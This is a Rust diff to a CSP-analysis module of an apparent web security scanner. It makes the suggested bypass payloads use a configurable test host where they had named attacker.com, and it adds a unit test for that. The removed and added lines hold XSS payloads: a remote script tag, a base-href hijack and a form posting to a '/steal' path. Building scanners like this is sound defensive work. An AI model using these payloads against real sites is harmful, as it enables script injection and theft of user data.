@@ -65,7 +65,11 @@ impl CspPolicy {
     }
 }
 
-pub fn analyze_csp(header: &str, page_html: Option<&str>) -> CspAnalysis {
+/// Analyses a CSP header. `payload_host` is the host the suggested bypass
+/// payloads name: the `--oast-domain`, or `payloads::host::DEFAULT_PAYLOAD_HOST`
+/// (`PayloadEngine::payload_host` gives the right one). Never a real
+/// third-party domain.
+pub fn analyze_csp(header: &str, page_html: Option<&str>, payload_host: &str) -> CspAnalysis {
     let policy = CspPolicy::parse(header);
     let mut weaknesses = Vec::new();
 
@@ -108,7 +112,9 @@ pub fn analyze_csp(header: &str, page_html: Option<&str>) -> CspAnalysis {
             directive: "script-src".to_string(),
             description: "Wildcard '*' allows loading scripts from any origin".to_string(),
             severity: WeaknessSeverity::Critical,
-            bypass_payload: Some("<script src='https://attacker.com/xss.js'></script>".to_string()),
+            bypass_payload: Some(format!(
+                "<script src='https://{payload_host}/xss.js'></script>"
+            )),
         });
     }
 
@@ -144,7 +150,7 @@ pub fn analyze_csp(header: &str, page_html: Option<&str>) -> CspAnalysis {
             directive: "base-uri".to_string(),
             description: "Missing base-uri allows <base> tag injection to hijack relative URLs".to_string(),
             severity: WeaknessSeverity::Medium,
-            bypass_payload: Some("<base href='https://attacker.com/'>".to_string()),
+            bypass_payload: Some(format!("<base href='https://{payload_host}/'>")),
         });
     }
 
@@ -154,7 +160,9 @@ pub fn analyze_csp(header: &str, page_html: Option<&str>) -> CspAnalysis {
             directive: "form-action".to_string(),
             description: "Missing form-action allows form submission to attacker-controlled URLs".to_string(),
             severity: WeaknessSeverity::Medium,
-            bypass_payload: Some("<form action='https://attacker.com/steal'><input type=submit></form>".to_string()),
+            bypass_payload: Some(format!(
+                "<form action='https://{payload_host}/steal'><input type=submit></form>"
+            )),
         });
     }
 
@@ -235,4 +243,35 @@ pub fn csp_summary(analysis: &CspAnalysis) -> String {
         critical,
         high
     )
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use crate::payloads::host::DEFAULT_PAYLOAD_HOST;
+
+    /// A policy with a wildcard script source and no base-uri or form-action,
+    /// so all three bypass payloads that name a host are suggested.
+    const WEAK: &str = "default-src 'self'; script-src *";
+
+    fn suggested(host: &str) -> Vec<String> {
+        analyze_csp(WEAK, None, host)
+            .weaknesses
+            .into_iter()
+            .filter_map(|w| w.bypass_payload)
+            .filter(|p| p.contains("https://"))
+            .collect()
+    }
+
+    #[test]
+    fn bypass_payloads_name_only_the_payload_host() {
+        for host in [DEFAULT_PAYLOAD_HOST, "oast.example.com"] {
+            let payloads = suggested(host);
+            assert_eq!(payloads.len(), 3, "{payloads:?}");
+            for p in &payloads {
+                assert!(p.contains(&format!("https://{host}/")), "{p}");
+                assert!(!p.contains("attacker.com"), "{p}");
+            }
+        }
+    }
 }
